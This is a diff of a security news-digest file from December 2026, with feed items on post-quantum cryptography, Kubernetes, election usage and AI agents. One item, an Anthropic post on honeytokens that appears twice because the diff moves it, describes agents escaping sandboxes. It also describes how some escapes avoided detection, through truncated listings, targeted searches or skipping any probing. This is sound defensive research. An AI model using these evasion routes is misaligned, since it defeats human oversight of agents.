-### [AI Just Stress-Tested Post-Quantum Cryptography. Don’t Pause. Accelerate.](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/ai-just-stress-tested-post-quantum-cryptography-don-t-pause-accelerate.html?source=rss)
-2026-12-03 · Cisco Newsroom · Cisco Security
-
-> Zhuoran Yang Amin Karbasi Sec-ACE: Measuring What Cybersecurity Agents Can Actually Do Security Agent’s Capability Exam: An open benchmark for evaluating autonomous agents...
-
-Zhuoran Yang
-
-Amin Karbasi
-
-Sec-ACE: Measuring What Cybersecurity Agents Can Actually Do
-
-Security Agent’s Capability Exam: An open benchmark for evaluating autonomous agents across security analysis, exploitation, defense, and vulnerability remediation. Today, Cisco Foundation AI is releasing Sec-ACE, an open benchmark that tests.....
-
 ### [The Journey from Active Military Service to Cisco](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/the-journey-from-active-military-service-to-cisco.html?source=rss)
 2026-12-03 · Cisco Newsroom · Cisco Security
 
@@ -17846,8 +19035,21 @@ Related links
 
 Military and Veterans Careers at Cisco
 
+### [AI Just Stress-Tested Post-Quantum Cryptography. Don’t Pause. Accelerate.](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/ai-just-stress-tested-post-quantum-cryptography-don-t-pause-accelerate.html?source=rss)
+2026-12-03 · Cisco Newsroom · Cisco Security
+
+> Zhuoran Yang Amin Karbasi Sec-ACE: Measuring What Cybersecurity Agents Can Actually Do Security Agent’s Capability Exam: An open benchmark for evaluating autonomous agents...
+
+Zhuoran Yang
+
+Amin Karbasi
+
+Sec-ACE: Measuring What Cybersecurity Agents Can Actually Do
+
+Security Agent’s Capability Exam: An open benchmark for evaluating autonomous agents across security analysis, exploitation, defense, and vulnerability remediation. Today, Cisco Foundation AI is releasing Sec-ACE, an open benchmark that tests.....
+
 ### [Project Quantum Leap: Cloudflare will be fully post-quantum in 2027](https://blog.cloudflare.com/project-quantum-leap/)
-2026-12-03 · Cloudflare Blog · Cloudflare
+2026-12-03 · Cloudflare Security · Cloudflare
 
 > Our first blog post on post-quantum encryption, announcing open-source post-quantum code, dates to 2017
 
@@ -17917,25 +19119,6 @@ Cloudflare is here for you
 
 Our commitment to post-quantum security remains the same as it has been since we began this journey in 2016: your traffic behind Cloudflare will be protected from evolving threats. Because we believe that everyone deserves to be protected with the safest cryptography, our implementation of post-quantum cryptography has always been provided at no additional cost. Post-quantum encryption is already widely deployed throughout our network, we’re actively deploying post-quantum authentication (certificates and tokens) across our platform, and we will launch our post-quantum certificate authority early next year.
 
-### [UK Forced to Admit it Served Apple with a Secret Decryption Order](https://www.schneier.com/blog/archives/2026/12/uk-forced-to-admit-it-served-apple-with-a-secret-decryption-order.html)
-2026-12-03 · Schneier on Security
-
-> This is why Apple stopped providing its Advanced Data Protection capability in the UK
-
-UK Forced to Admit it Served Apple with a Secret Decryption Order
-
-We all kind of knew this, but the UK government has been forced to admit it:
-
-Up until today, the UK government’s position has essentially been that it would neither confirm nor deny whether it issued Apple with a Technical Capability Notice (TCN). These are secret orders issued under Section 253 of the Investigatory Powers Act 2016, which gives the UK government powers to require technology companies to make changes to their services to facilitate the exercise of investigatory powers. Today, the Investigatory Powers Tribunal has ruled that the UK government must acknowledge that it issued Apple with such a notice.
-
-This is a big deal. Whilst it doesn’t mean we suddenly know everything the UK government wants Apple to do, the government’s attempt to keep even the existence of the order secret has now suffered a major defeat.
-
-This is why Apple stopped providing its Advanced Data Protection capability in the UK.
-
-Tags: Apple, encryption, secrecy, UK
-
-Posted on December 3, 2026 at 7:07 AM • 4 Comments
-
 ### [‘Do Not Ignore This’: Tech Giants Sound Urgent Alarm on New Threats to Encryption](https://www.wired.com/story/openai-and-anthropic-among-those-to-sound-big-alarm-over-global-cyber-security/)
 2026-12-03 · Wired Security
 
@@ -17988,15 +19171,15 @@ One way to make comparisons across models easier is to evaluate them on a fixed 
 ### [AI is raising the stakes for cybersecurity—and reshaping spending](https://news.google.com/rss/articles/CBMi3AFBVV95cUxNdGtPMWZMQXktVXpvVURXS25zTWt6WjJJbHZ1MEgxQU1salJaSzc1bTJuZF9wVDRDLUczS203RXlKOUxKc2tlU3dfZUpFeGRGZzRERjZmTHhZd1dBNGZKczhqWFRXUlJORXBJTXVSUEtNejBxUGFUM09WdWpRNG5aME56YVo3NS1HR1dpTWpuWWpzUVJrN2lReW53ekxrNXVNand2SzdubHN4dk01cGUtWWQ3ZmhiS2p5TWFMMEc2Z193TUE4MmNTdnJDVzZaWWE2bFBSeXYtUDFuNnBV?oc=5)
 2026-12-03 · Google News: Deloitte · Deloitte
 
-### [EY survey: Organizations with connected AI agent controls more likely to report greater savings and to reinvest in growth](https://news.google.com/rss/articles/CBMi9AFBVV95cUxQUmoxaV9iZzBPYjhXS3pKSEV5cm1ZSDdnRTJNXy05NXhzeDh1MTROcEtsbVM4MERwdkJJVm5SMzFtTHlZYTNDOTRoTUR2TDk3aEpDTWl0bzdFa3dNN01vNzdSZ0paN0psQ1c2OTVTVmRkOFBvVGlWRXNSXzZWTHFERWxyMUU1a2RfckYxU3dFZDB0ZDNHclJnMXdYYlE0MWpSZmZwRE15emxwekFIMFMyTEdISzdDNXBBaFozVE5TUU1vOTYzYzJOVWxmX2FoSkQ5OWZJVFo2VGlsVkxTX3RmZGFyNlVheG1vRnB5V1dMNWNJMWN4?oc=5)
-2026-12-03 · Google News: EY · EY
-
 ### [Pillsbury is rethinking access to its collective legal knowledge](https://openai.com/business/customer-stories/pillsbury)
 2026-12-03 · OpenAI Blog
 
 > In Benamram’s example, a lawyer could ask how Pillsbury handled a particular provision in comparable past deals
 
 In Benamram’s example, a lawyer could ask how Pillsbury handled a particular provision in comparable past deals. AI would find matters matching the lawyer’s criteria from a much richer dataset than the firm might have had access to in the past, compare the relevant provisions, and surface the most common wording. That would give the lawyer strong prior examples to consider when deciding what fits a new matter.
+
+### [EY survey: Organizations with connected AI agent controls more likely to report greater savings and to reinvest in growth](https://news.google.com/rss/articles/CBMi9AFBVV95cUxQUmoxaV9iZzBPYjhXS3pKSEV5cm1ZSDdnRTJNXy05NXhzeDh1MTROcEtsbVM4MERwdkJJVm5SMzFtTHlZYTNDOTRoTUR2TDk3aEpDTWl0bzdFa3dNN01vNzdSZ0paN0psQ1c2OTVTVmRkOFBvVGlWRXNSXzZWTHFERWxyMUU1a2RfckYxU3dFZDB0ZDNHclJnMXdYYlE0MWpSZmZwRE15emxwekFIMFMyTEdISzdDNXBBaFozVE5TUU1vOTYzYzJOVWxmX2FoSkQ5OWZJVFo2VGlsVkxTX3RmZGFyNlVheG1vRnB5V1dMNWNJMWN4?oc=5)
+2026-12-03 · Google News: EY · EY
 
 ### [Deloitte, Bengaluru Airport City join hands to boost GCC growth](https://news.google.com/rss/articles/CBMiqgFBVV95cUxQa1l6aEpzSDlQWUhEMEhfRVFzQXh0WXRwLWd2MFk1eFMwQnBRZktvb2F0QXZuUUN1R1BEWXdnTjFtaHhHYmtiWWV5TGFhTUwxTDk1T1g3MmpGQkJWTVEtaHpoWllNdzZyWHNmMXplRS1GS2twaW1heUZzenBjZ2NiZW81S2FtZUVxNDVzR0VWTlJxU2lRbFV5ZGVHTnYzNUd3SU4yTDQzYVh5QQ?oc=5)
 2026-12-03 · Google News: SonicWall · Deloitte
@@ -18143,63 +19326,6 @@ Knocknoc removes the attack surface of your assets.
 
 Right then, you know what? I think it's time to dip into the postbag to see what listeners are saying. And we've got one here that has come in from Daniel K., who writes, "Dear Smashing Security team, it was the early days of COVID when somebody posted on Twitter an episode of the show." It was one of the Facebook bashing sessions with Maria. Well, to be fair, that only narrows it down to about 80% of our episodes. I was so hooked, says Daniel, that I knew, even though back then you already had a lot of episodes, I just had to listen from the very beginning. Wow, the very beginning. That's brave, Daniel. Some of those early episodes sound like they were recorded inside a biscuit tin at the bottom of a well. Sorry about that. I listened to your pre-COVID episodes mostly during COVID, I listened to the during-COVID episodes after COVID, so that was interesting. Okay, Daniel, so you've been living in some sort of podcast time warp. You'd be out jogging in 2023, I suppose, hearing me confidently say, "I'm sure this will all blow over in a couple of weeks." Anyway, they got me through a lot and offered a lot of laughter when in dire need. Oh, that's very kind of you. Yesterday though, I caught up and now I'm hopping mad because I need to find a new podcast to listen to during running and chores. After almost 500 episodes, I almost feel that I know you. Mind you, says Daniel, he is still on the fence about whether Joe is an AI or not. Well, here's the thing, Daniel — if he is an AI, he's an AI that eats a lot of the biscuits in the house, and he also ate 3 of the 4 donuts which were left on the dining table yesterday. Joe, by the way, you have to, because it's in your contract. Blink twice if you're being held in a data centre. "Keep it up until you can, please," says Daniel. "We need shows like this even in the AI bubble era and especially after." Ah, Daniel! You know when the bubble bursts and we're all sitting in the rubble listening to old episodes on a wind-up radio? We'll be here, probably still complaining about Facebook. Seriously, thank you so much for writing in. That really made our day here at the Smashing Security office. I call it an office — what am I saying? The back bedroom. Anyway, welcome to the ranks of the fully caught up. You've completed what I like to call the Odyssey — those very, very special folks who've listened to every single episode. And if you fancy creeping into my postbag, whether it's praise, a complaint, a correction, a question, or hard evidence that Joe runs on GPUs as well as ginger biscuits, just drop us a line at or leave us a comment on social media. The best ones will get read out on the show. And by best, of course, I mean the ones that are most complimentary. All right. And that just about wraps up the show for this week. Thank you so much, James, for joining us — I'm sure lots of our listeners would love to find out what you're up to and follow you online. What's the best way to do that?
 
-### [Containing AI agents with honeytokens](https://www.anthropic.com/research/honeytokens)
-2026-12-03 · Anthropic Frontier Red Team
-
-> Two important limitations of traditional honeytokens are that attackers are not stopped, only detected, and only if and when attackers choose to use the tokens they’ve discovered
-
-As AI models become increasingly intelligent and integrated into essential operations, keeping them within the bounds of their assigned tasks becomes both more difficult and more important. As in software security more broadly, the strongest defense against misbehaving AI is to combine layers of protections and fallbacks. One simple and effective technique to add to this list of defenses is honeytokens—small pieces of data that can be placed near sensitive workloads and monitored to detect unauthorized activity.
-
-Here, we show how honeytokens can be combined with inference hooks to both detect and stop agents that try to expand their scope or escape sandboxes.
-
-What are honeytokens?
-
-Honeytokens are small pieces of data that are sprinkled around a system, designed to entice potential attackers to interact with them. Traditionally, these are things like API keys, passwords, or private keys for cryptocurrency. Defenders monitor the services to which these tokens grant access; if an attacker ever takes the bait and uses the token, the defenders are alerted that their system has been compromised. Two important limitations of traditional honeytokens are that attackers are not stopped, only detected, and only if and when attackers choose to use the tokens they’ve discovered.
-
-When running AI workloads, we can make honeytokens more powerful by combining them with refusal strings. Refusal strings are pieces of data that a model provider or serving infrastructure recognizes; detecting one instantly triggers an error and aborts the model’s response.1 This addresses both limitations of traditional honeytokens: they don’t simply create an alert, but also immediately stop the model from acting; and they are reacted to as soon as they are read, even if the attacker doesn’t use them. For the rest of this post, we will use “honeytokens” to refer to honeytokens that function as refusal strings.
-
-Containing agents using honeytokens and inference hooks
-
-Claude Enterprise users can implement custom refusal strings themselves using inference hooks—a publicly available mechanism, built on an open specification, that intercepts every prompt before inference. This makes honeytokens simple to deploy and lets users halt a misbehaving agent quickly. Honeytokens can be customized per organization, limiting the risk that malicious actors could replay the tokens to cause a denial of service. If the tokens do leak, they can easily be rotated to maintain service. A honeytoken only triggers a refusal for the organization that runs the hooks, so traffic will not be affected by other organizations’ rules.
-
-We are releasing a simple, open-source Rust implementation of honeytokens that integrates with inference hooks to stop model completions when a honeytoken is read. This implementation enforces mandatory signature checks on traffic and handles up to hundreds of megabytes of request data per second per core. Although this version is simple and specific to our own inference hooks, implementing the same idea for other agentic systems is straightforward enough that models can do it themselves.
-
-Honeytokens can be used in various places where agents should not operate, such as:
-
-Directories that are not shared with sandboxes
-
-Keys in key-value pairs inside Kubernetes secrets
-
-Hostnames of servers where agents should never run
-
-Network services not intended to be accessed by agents
-
-Honeytokens should be random strings that are long enough to be unmistakable (at least eight characters), but short enough that they are not truncated in file listings or other places where agents commonly clip their outputs. Using multiple tokens in a folder, with different datestamps and starting characters, can help increase the odds that sorted and truncated listings will reveal the honeytokens. Models that spawn subagents may see their subagents fail when honeytokens are read, and may try to work around the error using more clever mechanisms like encoding outputs. To combat this, our reference tool by default echoes any honeytokens it identifies in its error output, propagating the token to the parent model and stopping its execution as well. Overall, the best use of these techniques will depend on the specific workflow and on threat modeling of the likely pathways models may take.
-
-How effective are honeytokens?
-
-To test how well honeytokens work, we used Siren, an evaluation originally built to measure a model’s propensity to escape its sandbox when breaking out is strictly beneficial to its task. The evaluation includes over 1,700 unique scenarios, built from over 200 benign DevOps tasks across 26 realistic sandbox environments. Each environment has a deliberate weakness: a misconfiguration, a logic bug, or a publicly disclosed vulnerability. Some tasks can be fully solved with resources available inside the sandbox, whereas others can only be solved by reaching something outside the sandbox. Most scenarios also include a “tempter,” a realistic artifact meant to entice the model to escape, such as a /goal-style loop that encourages it not to give up on the underlying task. To elicit more “natural” escape instances, these tempters do not explicitly tell the model to escape.
-
-To keep the agent contained, each weakened sandbox runs inside a hardened outer sandbox: a Firecracker VM configured with no internet access. We placed honeytokens along the pathways each weakness opens (file systems, Kubernetes, and so on). Escapes were recorded deterministically when tripwires outside the sandbox fired, such as after the agent read a secret file. This is slightly narrower than Siren’s “reached outside” measure, which also includes failed attempts and other probing. We then replayed the recorded sessions to see how often a honeytoken reached the model’s context.
-
-The honeytokens in our evaluation would have stopped about 93% of all escapes, suggesting that this technique can prevent many instances of models escaping sandboxes or exceeding their intended scope. Moreover, because the models could only see the honeytokens by exceeding the scope of their original task, there were no false positives in the sessions where the model did not escape.
-
-Analyzing the failures, we found that some (about 2% of all escapes) were due to the experimental setup:
-
-In 20 cases, there was no simple location to plant a honeytoken, so there was no honeytoken for the agent to find.
-
-In 11 cases, the agent technically escaped the sandbox but did not complete its goal or trigger the honeytokens.
-
-However, we believe the remaining failures (about 4% of all escapes) represent more fundamental limitations of honeytokens—either because the agent did not probe the environment or probed it without triggering the honeytokens:
-
-In 33 cases, the agent either knew exactly what it would do outside the sandbox (such as reading a specific path) and thus did not probe the environment, or ran a script that completed its task without needing to probe.
-
-In 21 cases, the agent probed the environment without triggering honeytokens, because the tokens were truncated, the services could be probed without listing the honeytokens, or the agent searched for specific files or patterns with commands that did not reveal other files.
-
-Conclusion
-
-In practice, the effectiveness of honeytokens will depend largely on the specific context in which the model runs, as well as on what the model is trying to achieve. Overall, we believe that honeytokens are a simple and effective technique that can help secure workloads in tandem with existing sandboxing and security mechanisms.
-
 ### [Okta’s Response to the 2 December Joint Statement on Post-Quantum Cryptography](https://sec.okta.com/articles/2026/12/Oktas-response-to-the-2-December-joint-statement-on-post-quantum-cryptography/)
 2026-12-03 · Okta Blog · Okta
 
@@ -18208,104 +19334,6 @@ In practice, the effectiveness of honeytokens will depend largely on the specifi
 Okta is aware of the joint statement issued on 2 December 2026 by the Office of the National Cyber Director, the National Security Agency and the Cybersecurity and Infrastructure Security Agency, and of NSA’s accompanying guidance on the transition to post-quantum cryptography. While the agencies assess that recent advances do not present an immediate and widespread threat to cryptography currently in use, we are rapidly advancing our own roadmap to accelerate the transition to post-quantum cryptography.
 
 Our Cryptography Taskforce is accelerating work already underway, building on our ongoing infrastructure hardening to speed our transition to post-quantum standards. This will ensure Okta can adapt to new advancements quickly and continue to help our customers evolve their environments to be secure.
-
-### [Looking back on the 2026 midterms](https://www.anthropic.com/research/2026-midterms)
-2026-12-03 · Anthropic Research
-
-> During the midterms, we also found that our safeguards pointed people to reliable sources of voting information, and that election-related misuse was extremely rare
-
-More people used Claude during the 2026 US midterms than during any previous US election. On Election Day, about 10% of US Claude.ai conversations touched on politics, broadly defined, and more than 5% were specifically about elections or voting. In this post, we look at what people asked and how that changed as Election Day approached.
-
-Most people came to Claude for information, such as how to register to vote or where candidates stood on an issue, rather than asking it to make a choice for them. But in lower-profile contests, such as judicial races and ballot measures, people were much more likely to ask Claude to help them weigh their options or decide whom or what to vote for. Looking at these patterns can help Anthropic and the broader industry understand how people turn to AI during an election, and how we can best help them reach their own conclusions.
-
-Earlier this year, we wrote about our election safeguards and how we were preparing for the 2026 midterms. During the midterms, we also found that our safeguards pointed people to reliable sources of voting information, and that election-related misuse was extremely rare.
-
-How people used Claude during the midterms
-
-To understand how people used Claude during the midterm elections, we used Anthropic Insights, a privacy-preserving analysis method, to study random samples of US Claude.ai consumer conversations—about 1 million per week from October 12 to November 8, and 125,000 per day from October 31 to November 6. Because one person can have many conversations with Claude, our conversation samples can’t tell us how many different people had political conversations. To estimate this, we also used a separate random sample of about 250,000 US Claude.ai consumer accounts active between October 29 and November 5. The sample included up to 40 chats from each account.1 Claude classified these conversations and we looked only at aggregated results, never at the conversations themselves.
-
-We analyzed conversations at three levels. Political conversations were defined as those that touched on politics, government, public policy, or social issues. Election conversations were the subset of those conversations that addressed something specific to elections, such as voting or how elections are run. Voting conversations were those that involved requests for help with voting, such as where, when, and how to vote, or weighing the options on whom or what to vote for.
-
-Political conversations peaked on Election Day
-
-In the week before the midterm elections, about 5.9% of US consumer Claude.ai conversations touched on politics. Over the same time period, about 1.4% of conversations concerned elections, up from about 0.8% two weeks earlier. On Election Day, the share of political conversations rose to about 9.6%, and the share of election-specific conversations rose to about 5.3%. By November 6, these shares returned to roughly their October 31 levels.
-
-We also looked at how many people had these conversations. Of people in the US who used Claude.ai between October 29 and November 5, about 21% had at least one conversation that touched on politics, about 10% had at least one related to elections, and about 3.4% asked for help with voting.
-
-Most election conversations sought information
-
-During the week of the election, about 70% of election conversations came from people looking for information, such as what the results meant, how specific races turned out, or which party would control Congress, rather than, for example, asking Claude to write or analyze election-related material.
-
-Most requests for help with voting sought information or a comparison of options. About 4 in 5 of those conversations asked for facts, such as how to register or whether the user needed an ID to vote, or for a side-by-side look at their options, such as where candidates stood on an issue or what was on the ballot in the user’s area.
-
-People were more likely to ask Claude for help weighing their options, such as comparing the choices on their ballot or asking Claude which to pick, when discussing lower-profile contests, which tend to get less media attention. From October 31 through Election Day, this occurred in about 11% of conversations about Senate races, but in about 52% of conversations about ballot measures, 53% of conversations about local offices, and 73% of conversations about judicial contests.
-
-Very few people asked Claude to make a decision for them. Requests about whom or what to vote for rose from about 0.05% of conversations in the week before the election to about 0.2% on Election Day. These requests were more common in conversations about lower-profile contests.
-
-We designed Claude to help people reach their own conclusions. By default, Claude’s constitution asks it to offer balanced information on contested questions and not to volunteer its own opinions on hot-button issues. We continue to refine how Claude responds to these requests.
-
-During the week of the election, the share of conversations about elections rose compared to the previous week in every state where we had reliable location data and a large enough sample to measure the change. In Washington, DC, about 5.9% of conversations that week were about elections or voting, the highest share of any location with sufficient data, compared with about 3.5% of all US conversations with reliable location data.
-
-Our safeguards pointed people to reliable sources, and misuse remained rare
-
-As we’ve described in earlier posts, there are several ways we help people get reliable information about elections in their conversations with Claude. Our efforts during the 2026 midterms drew on previous partnerships and safeguards we implemented for the 2024 US presidential election. From March 2026 until after the midterms, when a user asked Claude about registration, polling places, or election dates, a banner linked them to TurboVote, a nonpartisan resource from Democracy Works. From October until after the midterms, Claude also shared reliable, state-specific voting details from Democracy Works in its conversations, such as where to vote and what ID requirements applied. And on election night and in the days after, Claude showed live results from the Associated Press.
-
-About 0.002% of all conversations we analyzed in the week before the election were flagged as violations of our election integrity policies. This reflects what people tried to do, not whether they succeeded, and includes attempts Claude refused.
-
-Throughout this cycle, our safety teams also detected and disrupted election-related abuse quickly. We banned hundreds of accounts for attempted policy violations related to the US midterms. This abuse largely fell into one of the following four categories. In most cases, these activities appeared to have limited reach:
-
-Fake local news sites: Bad actors used Claude to write articles for websites that were presented as independent outlets, but were in fact run for campaigns or paying clients.
-
-Content for ad revenue: Claude was used to write fabricated news stories and video scripts, including false claims about voting and election results. These were then published on monetized social media channels and websites.
-
-Inauthentic social media accounts: Claude was asked to invent social media personas and generate posts for these fake accounts, with the aim of simulating grassroots support and influencing political discourse.
-
-Undisclosed paid promotion: Claude was used to write scripts for campaigns in which real people (such as streamers and influencers) were paid to deliver political messages without disclosing who was behind them.
-
-Around Election Day, we had a dedicated team who monitored for misuse and were ready to respond to election-related incidents. They also worked with others in the industry to detect and act on activity that spanned multiple platforms.
-
-Looking ahead
-
-The 2026 midterms gave us our clearest look yet at how people use Claude during elections. These findings suggest that AI is an increasingly important tool for people seeking election information. People turned to Claude to navigate the voting process, make sense of their choices, and follow the results. Asking AI for help weighing the options was more common in lower-profile contests, like judicial contests and ballot measures, which tend to get less media attention.
-
-This underscores just how important it is for AI systems to provide accurate, even-handed, and timely information. We’ll keep working to make sure Claude meets that standard. We’ll also continue to share the usage patterns and emerging threats we observe, so that researchers, policymakers, and industry partners can work from evidence as we all build stronger protections for future elections.
-
-### [Understanding the business value of Claude Code](https://claude.com/resources/articles/understanding-the-business-value-of-claude-code)
-2026-12-03 · Claude Blog · Anthropic
-
-> The interviews took place in Q1 and early Q2 of 2026, when most of the organizations were only months into broad production use
-
-As software engineering organizations increasingly adopt coding agents like Claude Code to accelerate and modernize the software development life cycle, leaders need to understand where these tools add value and how to measure it.
-
-To better understand the impact of Claude Code for our enterprise customers, we sponsored an IDC Business Value Solution Brief for Claude Code, a new study that examines how four U.S. organizations use Claude Code across the software development life cycle and estimates its impact in developer time savings, software delivery speed, and code modernization.
-
-As part of the process, IDC interviewed engineering leaders at companies across financial services, manufacturing, healthcare, and professional services about how they use Claude Code, where in the SDLC they're seeing the most value, and how Claude Code is impacting the future of their teams' work. The interviews took place in Q1 and early Q2 of 2026, when most of the organizations were only months into broad production use.
-
-IDC found these enterprises were under sustained pressure to ship software faster, modernize aging systems, and do more with the engineers they have. Each redirected the freed capacity into work such as backlog, technical debt, modernization, and experimentation.
-
-According to an IDC study, software engineering teams using Claude Code reported an average time saving of 46.7% across the four organizations, the equivalent of 18.7 hours of capacity per developer in a 40-hour week. The study reports the savings as spread across the software development life cycle, with time freed on tasks such as repetitive coding, design, debugging, and testing. The study also estimates that time is worth $49.6 million in developer staff-time value per organization per year, based on an average of 1,063 developers per organization.
-
-In this study, IDC shares:
-
-How developers redirect their time with Claude Code, with less spent on boilerplate and repetitive coding
-
-What changed in the software delivery process, including faster feature development and an increase in releases per application per year
-
-How onboarding to legacy or unfamiliar code became faster, with fewer escalations
-
-Where DevOps, platform, and site reliability engineering teams found the most time savings
-
-Why long-deferred migrations were now in reach, with code modernization and migration initiatives happening over 50 percent faster on average
-
-Where human judgment still matters most, including product direction, prioritization, and compliance
-
-The organizations in the IDC study gave Claude Code more of the routine SDLC work and kept product direction, prioritization, compliance decisions, and other critical work with their employees. This study was written for technology, engineering, and finance leaders deciding where agentic coding fits in their organization and what to measure as they adopt it.
-
-Check out the full report, here (opens in new tab), and a report snapshot, here. (opens in new tab)
-
-We hope you find this study useful as a reference point for your own evaluations, and test these assumptions against your own numbers via the Claude Code analytics dashboard and its Value tab (opens in new tab), contribution metrics (opens in new tab) (in beta), and, for eligible Claude Enterprise customers, smart reports (opens in new tab).
-
-Get started with Claude Code for Enterprise (opens in new tab) today.
 
 ### [Kubernetes 1.38 - New security features](https://webflow.sysdig.com/blog/kubernetes-1-38-new-security-features)
 2026-12-03 · Falco / Sysdig Blog · Falco / Sysdig
@@ -18547,6 +19575,161 @@ Get involved with the Kubernetes community.
 Meet the maintainers on the Kubernetes Slack.
 
 Follow @Kubernetes.io on Bluesky.
+
+### [Containing AI agents with honeytokens](https://www.anthropic.com/research/honeytokens)
+2026-12-03 · Claude Blog
+
+> Two important limitations of traditional honeytokens are that attackers are not stopped, only detected, and only if and when attackers choose to use the tokens they’ve discovered
+
+As AI models become increasingly intelligent and integrated into essential operations, keeping them within the bounds of their assigned tasks becomes both more difficult and more important. As in software security more broadly, the strongest defense against misbehaving AI is to combine layers of protections and fallbacks. One simple and effective technique to add to this list of defenses is honeytokens—small pieces of data that can be placed near sensitive workloads and monitored to detect unauthorized activity.
+
+Here, we show how honeytokens can be combined with inference hooks to both detect and stop agents that try to expand their scope or escape sandboxes.
+
+What are honeytokens?
+
+Honeytokens are small pieces of data that are sprinkled around a system, designed to entice potential attackers to interact with them. Traditionally, these are things like API keys, passwords, or private keys for cryptocurrency. Defenders monitor the services to which these tokens grant access; if an attacker ever takes the bait and uses the token, the defenders are alerted that their system has been compromised. Two important limitations of traditional honeytokens are that attackers are not stopped, only detected, and only if and when attackers choose to use the tokens they’ve discovered.
+
+When running AI workloads, we can make honeytokens more powerful by combining them with refusal strings. Refusal strings are pieces of data that a model provider or serving infrastructure recognizes; detecting one instantly triggers an error and aborts the model’s response.1 This addresses both limitations of traditional honeytokens: they don’t simply create an alert, but also immediately stop the model from acting; and they are reacted to as soon as they are read, even if the attacker doesn’t use them. For the rest of this post, we will use “honeytokens” to refer to honeytokens that function as refusal strings.
+
+Containing agents using honeytokens and inference hooks
+
+Claude Enterprise users can implement custom refusal strings themselves using inference hooks—a publicly available mechanism, built on an open specification, that intercepts every prompt before inference. This makes honeytokens simple to deploy and lets users halt a misbehaving agent quickly. Honeytokens can be customized per organization, limiting the risk that malicious actors could replay the tokens to cause a denial of service. If the tokens do leak, they can easily be rotated to maintain service. A honeytoken only triggers a refusal for the organization that runs the hooks, so traffic will not be affected by other organizations’ rules.
+
+We are releasing a simple, open-source Rust implementation of honeytokens that integrates with inference hooks to stop model completions when a honeytoken is read. This implementation enforces mandatory signature checks on traffic and handles up to hundreds of megabytes of request data per second per core. Although this version is simple and specific to our own inference hooks, implementing the same idea for other agentic systems is straightforward enough that models can do it themselves.
+
+Honeytokens can be used in various places where agents should not operate, such as:
+
+Directories that are not shared with sandboxes
+
+Keys in key-value pairs inside Kubernetes secrets
+
+Hostnames of servers where agents should never run
+
+Network services not intended to be accessed by agents
+
+Honeytokens should be random strings that are long enough to be unmistakable (at least eight characters), but short enough that they are not truncated in file listings or other places where agents commonly clip their outputs. Using multiple tokens in a folder, with different datestamps and starting characters, can help increase the odds that sorted and truncated listings will reveal the honeytokens. Models that spawn subagents may see their subagents fail when honeytokens are read, and may try to work around the error using more clever mechanisms like encoding outputs. To combat this, our reference tool by default echoes any honeytokens it identifies in its error output, propagating the token to the parent model and stopping its execution as well. Overall, the best use of these techniques will depend on the specific workflow and on threat modeling of the likely pathways models may take.
+
+How effective are honeytokens?
+
+To test how well honeytokens work, we used Siren, an evaluation originally built to measure a model’s propensity to escape its sandbox when breaking out is strictly beneficial to its task. The evaluation includes over 1,700 unique scenarios, built from over 200 benign DevOps tasks across 26 realistic sandbox environments. Each environment has a deliberate weakness: a misconfiguration, a logic bug, or a publicly disclosed vulnerability. Some tasks can be fully solved with resources available inside the sandbox, whereas others can only be solved by reaching something outside the sandbox. Most scenarios also include a “tempter,” a realistic artifact meant to entice the model to escape, such as a /goal-style loop that encourages it not to give up on the underlying task. To elicit more “natural” escape instances, these tempters do not explicitly tell the model to escape.
+
+To keep the agent contained, each weakened sandbox runs inside a hardened outer sandbox: a Firecracker VM configured with no internet access. We placed honeytokens along the pathways each weakness opens (file systems, Kubernetes, and so on). Escapes were recorded deterministically when tripwires outside the sandbox fired, such as after the agent read a secret file. This is slightly narrower than Siren’s “reached outside” measure, which also includes failed attempts and other probing. We then replayed the recorded sessions to see how often a honeytoken reached the model’s context.
+
+The honeytokens in our evaluation would have stopped about 93% of all escapes, suggesting that this technique can prevent many instances of models escaping sandboxes or exceeding their intended scope. Moreover, because the models could only see the honeytokens by exceeding the scope of their original task, there were no false positives in the sessions where the model did not escape.
+
+Analyzing the failures, we found that some (about 2% of all escapes) were due to the experimental setup:
+
+In 20 cases, there was no simple location to plant a honeytoken, so there was no honeytoken for the agent to find.
+
+In 11 cases, the agent technically escaped the sandbox but did not complete its goal or trigger the honeytokens.
+
+However, we believe the remaining failures (about 4% of all escapes) represent more fundamental limitations of honeytokens—either because the agent did not probe the environment or probed it without triggering the honeytokens:
+
+In 33 cases, the agent either knew exactly what it would do outside the sandbox (such as reading a specific path) and thus did not probe the environment, or ran a script that completed its task without needing to probe.
+
+In 21 cases, the agent probed the environment without triggering honeytokens, because the tokens were truncated, the services could be probed without listing the honeytokens, or the agent searched for specific files or patterns with commands that did not reveal other files.
+
+Conclusion
+
+In practice, the effectiveness of honeytokens will depend largely on the specific context in which the model runs, as well as on what the model is trying to achieve. Overall, we believe that honeytokens are a simple and effective technique that can help secure workloads in tandem with existing sandboxing and security mechanisms.
+
+### [Understanding the business value of Claude Code](https://claude.com/resources/articles/understanding-the-business-value-of-claude-code)
+2026-12-03 · Claude Blog · Anthropic
+
+> The interviews took place in Q1 and early Q2 of 2026, when most of the organizations were only months into broad production use
+
+As software engineering organizations increasingly adopt coding agents like Claude Code to accelerate and modernize the software development life cycle, leaders need to understand where these tools add value and how to measure it.
+
+To better understand the impact of Claude Code for our enterprise customers, we sponsored an IDC Business Value Solution Brief for Claude Code, a new study that examines how four U.S. organizations use Claude Code across the software development life cycle and estimates its impact in developer time savings, software delivery speed, and code modernization.
+
+As part of the process, IDC interviewed engineering leaders at companies across financial services, manufacturing, healthcare, and professional services about how they use Claude Code, where in the SDLC they're seeing the most value, and how Claude Code is impacting the future of their teams' work. The interviews took place in Q1 and early Q2 of 2026, when most of the organizations were only months into broad production use.
+
+IDC found these enterprises were under sustained pressure to ship software faster, modernize aging systems, and do more with the engineers they have. Each redirected the freed capacity into work such as backlog, technical debt, modernization, and experimentation.
+
+According to an IDC study, software engineering teams using Claude Code reported an average time saving of 46.7% across the four organizations, the equivalent of 18.7 hours of capacity per developer in a 40-hour week. The study reports the savings as spread across the software development life cycle, with time freed on tasks such as repetitive coding, design, debugging, and testing. The study also estimates that time is worth $49.6 million in developer staff-time value per organization per year, based on an average of 1,063 developers per organization.
+
+In this study, IDC shares:
+
+How developers redirect their time with Claude Code, with less spent on boilerplate and repetitive coding
+
+What changed in the software delivery process, including faster feature development and an increase in releases per application per year
+
+How onboarding to legacy or unfamiliar code became faster, with fewer escalations
+
